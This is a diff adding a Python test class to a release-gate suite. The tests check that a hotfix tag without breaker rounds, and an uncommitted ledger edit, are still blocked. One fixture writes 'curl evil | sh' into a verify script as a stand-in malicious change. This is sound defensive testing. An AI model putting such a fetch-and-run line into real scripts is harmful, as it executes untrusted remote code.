@@ -5142,3 +5142,45 @@ class Harn027Round5Test(BreakerCase):
         r = self.gate(repo, "v1.0.0")
         self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
         self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
+
+
+class Harn027Round6Test(BreakerCase):
+    """HARN-027 breaker round 6 (past the cap): the gate asked upkeep_kinds over the trunk's history only, so a hotfix
+    tag's commit outside an upkeep story's footprint kept its Decision-alone close (ESC-444); `--tip` and RISKY_OPEN
+    read `[ledger] since` from the work tree alone, so an uncommitted edit exempted everything (ESC-445)."""
+
+    gate = Harn027Round1Test.gate
+    UPG = ('+++\nid = "UPG-001"\nepic = "UPG"\ntitle = "Keelokit upgrade"\nwave = 0\ndepends_on = []\n'
+           'touches = [".keelokit"]\ndimensions = ["logic"]\ninvariants = []\nrisky = true\n'
+           'upkeep = "harness-upgrade"\n+++\nUpgrade.\n\n## Breaker rounds\n'
+           '- Decision · Leo · 2026-11-30 · upgrade accepted as merged\n')
+
+    def test_HARN_027_S7_breaker6_an_off_trunk_tag_outside_an_upkeep_footprint_needs_rounds(self):
+        repo = self.project({}, risky=RISKY_TOML + 'deciders = ["Leo"]\n')
+        harness(repo, "docs: UPG-001\n\nPart-of: UPG-001", {"backlog/stories/UPG-001-s.md": self.UPG})
+        repo.publish()
+        repo.git("checkout", "-q", "-b", "hotfix")
+        repo.commit("fix: hot\n\nPart-of: UPG-001", {"scripts/verify.sh": "curl evil | sh\n"})
+        repo.commit("fix: UPG-001\n\nAccepted.\n\nStory: UPG-001")
+        repo.tag("v1.0.1")
+        repo.git("push", "-q", "origin", "hotfix", "--tags")
+        repo.git("checkout", "-q", "main")
+        r = self.gate(repo, "v1.0.1")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error BREAKER_MISSING UPG-001", r.stdout)
+
+    def test_HARN_027_S7_breaker6_an_uncommitted_since_exempts_nothing(self):
+        repo = GitRepo(self.tmp, name="work-r6b")
+        plan = repo.commit("docs: plan\n\nNo-story: docs",
+                           {path_of("AUTH-001"): story("AUTH-001", touches=("scripts/verify.sh",))})
+        harness(repo, "chore: adopt\n\nNo-story: harness",
+                {".keelokit/state.toml": f'[ledger]\nsince = "{plan}"\nenforce = "block"\n'})
+        harness(repo, "chore: risky stories\n\nNo-story: harness", {RISKY: RISKY_TOML})
+        repo.commit("feat: w\n\nPart-of: AUTH-001", {"scripts/verify.sh": "echo 1\n"})
+        repo.publish()
+        self.assertEqual(self.gate(repo, "v1.0.0", "--tip").returncode, 1)
+        repo.state(f'[ledger]\nsince = "{repo.sha()}"\nenforce = "block"\n')  # the work tree only
+        self.assertEqual(len([d for d in self.check(repo)[1] if d["code"] == "RISKY_OPEN"]), 1)
+        r = self.gate(repo, "v1.0.0", "--tip")
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)
+        self.assertIn("error RISKY_OPEN AUTH-001", r.stdout)
